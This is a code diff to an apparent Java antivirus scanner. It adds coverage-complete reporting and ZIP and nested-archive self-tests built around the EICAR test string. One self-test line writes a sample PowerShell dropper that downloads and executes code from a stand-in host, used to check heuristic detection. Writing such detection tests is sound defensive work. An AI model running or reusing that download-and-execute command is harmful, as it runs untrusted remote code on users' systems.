@@ -2,6 +2,8 @@ package ai.duckos.beelzebub;
 
 import java.nio.file.*;
 import java.security.MessageDigest;
+import java.util.zip.ZipEntry;
+import java.util.zip.ZipOutputStream;
 import java.util.*;
 import java.util.concurrent.atomic.AtomicBoolean;
 
@@ -12,6 +14,7 @@ public final class Main {
         if (args.length > 1 && args[0].equals("--scan")) {
             ScanResult result = new ScannerEngine(new SignatureCatalog()).scan(Path.of(args[1]), new AtomicBoolean(), null);
             System.out.println(json(result));
+            if (!result.coverageComplete()) System.exit(2);
             if (result.threatsFound() > 0) System.exit(1);
             return;
         }
@@ -42,6 +45,9 @@ public final class Main {
                 .append(escape(r.target().toString())).append("\",\"files_scanned\":").append(r.filesScanned())
                 .append(",\"bytes_scanned\":").append(r.bytesScanned()).append(",\"skipped\":").append(r.skipped())
                 .append(",\"failures\":").append(r.failures()).append(",\"cancelled\":").append(r.cancelled())
+                .append(",\"timed_out\":").append(r.timedOut())
+                .append(",\"budget_exceeded\":").append(r.budgetExceeded())
+                .append(",\"coverage_complete\":").append(r.coverageComplete())
                 .append(",\"duration_ms\":").append(r.duration().toMillis()).append(",\"findings\":[");
         for (int i=0;i<r.findings().size();i++) {
             var f=r.findings().get(i); if(i>0) out.append(',');
@@ -61,6 +67,32 @@ public final class Main {
             ScannerEngine engine = new ScannerEngine(new SignatureCatalog());
             var finding = engine.scanFile(test);
             if (finding == null || !finding.name().equals("EICAR test file")) throw new AssertionError("EICAR detector failed");
+
+            Path archive = temp.resolve("eicar.zip");
+            try (ZipOutputStream zip = new ZipOutputStream(Files.newOutputStream(archive))) {
+                zip.putNextEntry(new ZipEntry("payload/eicar.com"));
+                zip.write("x".repeat(65536).getBytes(java.nio.charset.StandardCharsets.US_ASCII));
+                zip.write(eicar.getBytes(java.nio.charset.StandardCharsets.US_ASCII));
+                zip.closeEntry();
+            }
+            var archiveFinding = engine.scanFile(archive);
+            if (archiveFinding == null || !archiveFinding.reason().contains("payload/eicar.com"))
+                throw new AssertionError("ZIP entry inspection failed");
+
+            Path archiveRoot = Files.createDirectory(temp.resolve("archive-root"));
+            Files.copy(archive, archiveRoot.resolve("eicar.zip"));
+            Path nested = archiveRoot.resolve("nested.zip");
+            try (ZipOutputStream zip = new ZipOutputStream(Files.newOutputStream(nested))) {
+                zip.putNextEntry(new ZipEntry("inner.zip"));
+                zip.write(new byte[] {'P', 'K', 3, 4, 0, 0, 0, 0});
+                zip.closeEntry();
+            }
+            ScanResult archiveScan = engine.scan(archiveRoot, new AtomicBoolean(false), null);
+            if (archiveScan.findings().stream().noneMatch(item -> item.name().equals("EICAR test file")))
+                throw new AssertionError("Directory ZIP scanning lost an inner finding");
+            if (archiveScan.coverageComplete() || archiveScan.skipped() == 0)
+                throw new AssertionError("Nested archive was incorrectly reported as fully scanned");
+
             Path script = temp.resolve("dropper.ps1");
             Files.writeString(script, "Invoke-Expression (New-Object Net.WebClient).DownloadString('https://invalid.local/x'); [Convert]::FromBase64String('AA==')");
             var heuristic = engine.scanFile(script);
